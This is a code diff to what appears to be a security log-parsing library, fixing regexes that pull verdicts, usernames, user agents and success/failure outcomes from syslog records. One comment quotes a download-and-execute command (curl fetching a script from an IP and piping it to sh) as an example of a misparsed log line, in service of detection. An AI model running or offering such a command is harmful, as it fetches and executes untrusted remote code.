@@ -1013,7 +1013,12 @@ export function _extVerdict(line: string): string | undefined {
   // header with a JSON body, where the same explicit key reads `"action":"x"`
   // rather than `action=x`. Only the key's own closing quote is allowed — this
   // still requires an explicit key and never reads free text.
-  const m = /\b(?:action_taken|action|result|disposition|verdict|outcome|decision|enforcement)"?\s*[=:]\s*"?([A-Za-z][A-Za-z_ -]{1,30}?)"?(?=[\s,;"}\]]|$)/i.exec(line);
+  // The terminator set includes `|`. Plenty of products in this family are
+  // PIPE-delimited with no spaces around the delimiter, and without it the lazy
+  // capture had to stop at an interior SPACE instead: `action=Question
+  // Asked|object=…` yielded "Question", silently truncating a two-word verdict
+  // at its first word. A pipe is always a delimiter, never part of a verdict.
+  const m = /\b(?:action_taken|action|result|disposition|verdict|outcome|decision|enforcement)"?\s*[=:]\s*"?([A-Za-z][A-Za-z_ -]{1,30}?)"?(?=[\s,;"}\]|]|$)/i.exec(line);
   const v = m?.[1]?.trim();
   if (!v || v.length > 32) return undefined;
   // A verdict of "unknown" is not a verdict. Leaving the field empty says the
@@ -1022,11 +1027,29 @@ export function _extVerdict(line: string): string | undefined {
   return /^(?:n\/?a|unknown|none|null|undefined|-)$/i.test(v) ? undefined : v;
 }
 
+// Words that follow "user" in ordinary English prose rather than naming an
+// account: "the user directory service", "user session expired", "no user data
+// found", "user interface updated". Two places harvest a space-separated
+// principal — the generic syslog parser and parseLogLine's post-parse
+// enrichment — and each had grown its OWN copy of this list, so a word stopped
+// in one still slipped through the other and landed in the user column anyway.
+// One list, used by both. A genuine account named one of these is refused,
+// which is the cheaper mistake: an empty user column can be counted, while a
+// fabricated one is treated as a real principal by every groupBy-user rule and
+// every UEBA baseline, and it splits a threshold window instead of leaving it
+// empty.
+export const USER_PROSE_STOPWORDS = /^(?:directory|session|sessions|data|interface|account|accounts|name|names|id|ids|list|lists|group|groups|profile|profiles|agent|agents|input|record|records|management|activity|access|credential|credentials|information|details|settings|preferences|table|database|space|mode|level|type|types|count|limit|quota|role|roles|policy|policies|object|objects|context|token|tokens|password|passwords|login|logon|logins|found|none|unknown|error|errors|and|or|is|was|has|have|not|no|for|with|from|by|to|in|on|of|the|a|an)$/i;
+
 // The principal a syslog line names, by explicit key. `db_user`/`os_user` are
 // included because the database-activity products in this family identify the
 // actor that way and nothing else in the line does.
 export function _extActor(line: string): string | undefined {
-  const m = /\b(?:username|user_name|user|db_user|dbuser|os_user|osuser|account_name|accountname|principal|actor|logonid|logon_id|userid|acid)"?\s*[=:]\s*"?([^\s",;{}[\]]{1,128})"?/i.exec(line);
+  // …and `|` is excluded from the value the same way, for the same reason. On a
+  // pipe-delimited record the username otherwise swallowed the remainder of the
+  // segment — `ACME\jrivera|action=Question Asked|object=…` landed in the user
+  // column, an account name that joins to nothing anywhere and that gives the
+  // column unbounded cardinality. No principal contains a pipe.
+  const m = /\b(?:username|user_name|user|db_user|dbuser|os_user|osuser|account_name|accountname|principal|actor|logonid|logon_id|userid|acid)"?\s*[=:]\s*"?([^\s",;{}[\]|]{1,128})"?/i.exec(line);
   const v = m?.[1];
   return v && !/^(?:n\/?a|unknown|none|null|-)$/i.test(v) ? v : undefined;
 }
@@ -1782,7 +1805,19 @@ export function _extractDetectionFields(raw: string, msg: string): Record<string
   // merely declining to invent one.
   const ua = _kvMatch(text, ["User-Agent", "User_Agent", "UserAgent", "user_agent", "rawUserAgent"], "[^\"]{1,300}")
           ?? text.match(/cs\(User-Agent\)\s*[=:]\s*"([^"]{1,300})"/i)?.[1]
-          ?? text.match(/"([^"]*(?:Mozilla|curl|wget|python|Go-http|okhttp|axios|PostmanRuntime)[^"]{0,250})"\s*$/i)?.[1];
+          // Apache combined-log fallback: the LAST quoted token on the line.
+          // This used to accept any quoted string that CONTAINED one of these
+          // client names anywhere in it, which is a much weaker claim than it
+          // looks — a Docker line ending in
+          //   cmd="/bin/sh -c curl http://203.0.113.66/a.sh | sh"
+          // filed a container's exec command line as the request's user agent,
+          // so the one field naming a download-and-execute became a UA string
+          // and every UA-keyed rule saw a value that is not a client at all.
+          // Real agents are `Product/version`, and they START with the product
+          // token — anchoring there keeps `curl/7.68.0`, `Mozilla/5.0 (…)` and
+          // `python-requests/2.31.0` while refusing a sentence that merely
+          // mentions curl.
+          ?? text.match(/"((?:Mozilla|curl|Wget|python-requests|python-urllib|Go-http-client|okhttp|axios|PostmanRuntime|Java|Apache-HttpClient)\/[^"]{0,250})"\s*$/i)?.[1];
   if (ua) out.userAgent = ua.trim().slice(0, 300);
   // File name / path.
   const fn = _kvMatch(text, ["FileName", "file_name", "filename"], "[^\",;\\s]{1,300}");
@@ -1797,8 +1832,24 @@ export function _extractDetectionFields(raw: string, msg: string): Record<string
   const mitre = text.match(/\b(T\d{4}(?:\.\d{3})?)\b/);
   if (mitre) out.mitreTechniqueId = mitre[1];
   // Outcome (success/failure) — ECS canonical.
-  const outcome = _kvMatch(text, ["event_outcome", "event\\.outcome", "outcome", "result"], "success|failure|allow|deny|block|denied|allowed|accept|rejected");
-  if (outcome) out.outcome = /success|allow|accept/i.test(outcome) ? "success" : "failure";
+  //
+  // The value list used to name only `failure`, so `Result=Failed` — the past
+  // tense every Windows and Hyper-V event actually writes — matched nothing and
+  // the record carried NO outcome at all, while its `Result=Success` sibling
+  // carried one. A failed export of a domain-controller VM was therefore
+  // indistinguishable, on the outcome column, from an event with no outcome to
+  // report. Both tenses are named now, along with the other spellings vendors
+  // use for the same two answers.
+  //
+  // `(?![\w-])` ends the value at a word boundary. Without it `block` matched
+  // the prefix of `blocked` and, more to the point, a bare `fail` would have
+  // matched `failover` — a healthy HA transition read as a failure. Every value
+  // that matched before still matches and still classifies the same way; the
+  // lookahead only stops a short alternative from claiming a longer word.
+  const outcome = _kvMatch(text, ["event_outcome", "event\\.outcome", "outcome", "result"],
+    "(?:succeeded|successful|success|allowed|allow|accepted|accept|permitted|permit|passed|ok"
+    + "|failure|failed|error|denied|deny|blocked|block|rejected|reject|refused|timeout)(?![\\w-])");
+  if (outcome) out.outcome = /^(?:succeeded|successful|success|allowed|allow|accepted|accept|permitted|permit|passed|ok)$/i.test(outcome) ? "success" : "failure";
   return Object.keys(out).length > 0 ? out : undefined;
 }
 
